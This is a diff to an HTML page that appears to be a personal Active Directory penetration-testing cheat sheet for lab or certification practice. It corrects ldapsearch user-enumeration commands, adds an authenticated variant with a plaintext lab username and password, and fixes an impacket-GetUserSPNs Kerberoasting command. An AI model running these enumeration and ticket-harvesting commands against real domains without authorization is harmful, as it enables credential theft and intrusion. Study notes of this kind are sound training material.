@@ -59,7 +59,8 @@ Find-DomainShare #Find shares in the domain
             <h3>User enumeration</h3>
             <ul>
                 <p>User enumeration via ldapsearch </p>
-                <pre><code class="language-bash">ldapsearch -h 172.16.5.5 -x -b "DC=INLANEFREIGHT,DC=LOCAL" -s sub "(&(objectclass=user))"  | grep sAMAccountName: | cut -f2 -d" "</code></pre>
+                <pre><code class="language-bash">ldapsearch -H ldap://172.16.5.5 -x -b "DC=INLANEFREIGHT,DC=LOCAL" -s sub "(&(objectclass=user))"  | grep sAMAccountName: | cut -f2 -d" "   #Without auth
+ldapsearch -H ldap://10.10.187.146 -D 'Eric.Wallows@oscp.exam' -w 'EricLikesRunning800' -b "DC=oscp,DC=exam" -s sub "(&(objectclass=user))"  | grep sAMAccountName: | cut -f2 -d" "         #With auth                    </code></pre>
                 <p>From inside we can perform a query of the users to check description fields which could be useful.</p>
                 <pre><code class="language-bash">Get-LocalUser</code></pre>
                 <p>User enumration via SID</p>
@@ -305,7 +306,7 @@ print $0 ":" p[i]}' passwords.txt users.txt > combos.txt</code></pre>
                     <h3>Kerberoasting Attack</h3>
                     <ul>
                         <p>Allows an authenticated attacker to acquire tickets TGS of service accounts in the domain.</p>
-                        <pre><code class="language-bash">impacket-GetUsersSPNs DOMAIN.LOCAL/USER:PASSWORD -dc-ip TARGET_IP -request
+                        <pre><code class="language-bash">impacket-GetUserSPNs DOMAIN.LOCAL/USER:PASSWORD -dc-ip TARGET_IP -request
 impacket-GetUserSPNs DOMAIN.LOCAL/USER:PASSWORD -dc-ip TARGET_IP -request-user USERNAME</code></pre>
                         <p>In case you are targeting a user in another domain you could do</p>
                         <pre><code class="language-bash">impacket-GetUserSPNs  -target-domain FREIGHTLOGISTICS.LOCAL INLANEFREIGHT.LOCAL/wley -request</code></pre>
